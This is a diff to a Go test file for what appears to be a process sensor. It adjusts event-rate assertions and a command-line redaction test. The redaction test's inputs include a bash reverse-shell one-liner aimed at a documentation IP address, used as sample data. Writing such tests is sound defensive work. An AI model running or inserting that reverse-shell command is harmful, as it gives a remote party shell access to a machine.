@@ -154,7 +154,7 @@ func TestProcessSensorBoundsEventRate(t *testing.T) {
 	s.now = func() time.Time { return at(30).Add(time.Minute) }
 	source.entries = append(source.entries, processEntry{200, 1, at(40), "later"})
 	s.poll(context.Background())
-	if len(*events) != 6 || s.status.State != "degraded" {
+	if len(*events) != 10 || (*events)[5].Details["process_name"] != "later" || s.status.Dropped != 15 || s.status.State != "degraded" {
 		t.Fatalf("next minute must report again while the loss stays visible: %d %+v", len(*events), s.status)
 	}
 }
@@ -309,7 +309,7 @@ func TestRedactCommandLine(t *testing.T) {
 		}
 	}
 	for _, line := range []string{`ssh -p 8080 host`, `powershell -path C:\a -nop`, `bash -i >& /dev/tcp/192.0.2.1/44 0>&1`} {
-		if got := redactCommandLine(line); got != line {
+		if got := core.RedactCommandLine(line); got != line {
 			t.Errorf("%q changed to %q", line, got)
 		}
 	}
